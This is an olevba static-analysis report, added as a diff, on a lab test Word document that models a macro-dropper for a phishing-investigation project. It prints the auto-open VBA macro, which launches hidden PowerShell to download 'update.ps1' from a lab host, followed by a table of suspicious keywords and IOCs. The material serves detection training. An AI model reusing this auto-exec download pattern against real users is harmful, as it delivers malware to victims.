@@ -1,0 +1,49 @@
+﻿olevba 0.60.2 on Python 3.14.4 - http://decalage.info/python/oletools
+===============================================================================
+FILE: C:\Users\manem\Desktop\CyberSecurityProject\Phishing-Email-Investigation\samples\sample-02-testmaldoc.docm
+Type: OpenXML
+WARNING  For now, VBA stomping cannot be detected for files in memory
+-------------------------------------------------------------------------------
+VBA MACRO ThisDocument.cls 
+in file: word/vbaProject.bin - OLE stream: 'VBA/ThisDocument'
+- - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - 
+' -----------------------------------------------------------------------------
+' CONTROLLED LAB TEST DOC - models a macro-dropper for detection engineering.
+' Benign: only contacts a local lab web server (192.168.10.30) + writes a log.
+' Do NOT run outside the isolated lab. Analyze statically with:  olevba <file>.docm
+' -----------------------------------------------------------------------------
+Sub Document_Open()
+    AutoOpen
+End Sub
+
+Sub AutoOpen()
+    Dim c2 As String, cmd As String
+    c2 = "http://192.168.10.30:8080/update.ps1"          ' stand-in payload URL (lab only)
+    cmd = "powershell.exe -NoProfile -WindowStyle Hidden -Command " & _
+          "Invoke-WebRequest -Uri '" & c2 & "' -UseBasicParsing -OutFile $env:TEMP\u.log"
+    CreateObject("WScript.Shell").Run cmd, 0, False
+End Sub
+
++----------+--------------------+---------------------------------------------+
+|Type      |Keyword             |Description                                  |
++----------+--------------------+---------------------------------------------+
+|AutoExec  |AutoOpen            |Runs when the Word document is opened        |
+|AutoExec  |Document_Open       |Runs when the Word or Publisher document is  |
+|          |                    |opened                                       |
+|Suspicious|Shell               |May run an executable file or a system       |
+|          |                    |command                                      |
+|Suspicious|WScript.Shell       |May run an executable file or a system       |
+|          |                    |command                                      |
+|Suspicious|run                 |May run an executable file or a system       |
+|          |                    |command                                      |
+|Suspicious|powershell          |May run PowerShell commands                  |
+|Suspicious|NoProfile           |May run PowerShell commands                  |
+|Suspicious|Command             |May run PowerShell commands                  |
+|Suspicious|CreateObject        |May create an OLE object                     |
+|IOC       |http://192.168.10.30|URL                                          |
+|          |:8080/update.ps1    |                                             |
+|IOC       |192.168.10.30       |IPv4 address                                 |
+|IOC       |update.ps1          |Executable file name                         |
+|IOC       |powershell.exe      |Executable file name                         |
++----------+--------------------+---------------------------------------------+
+
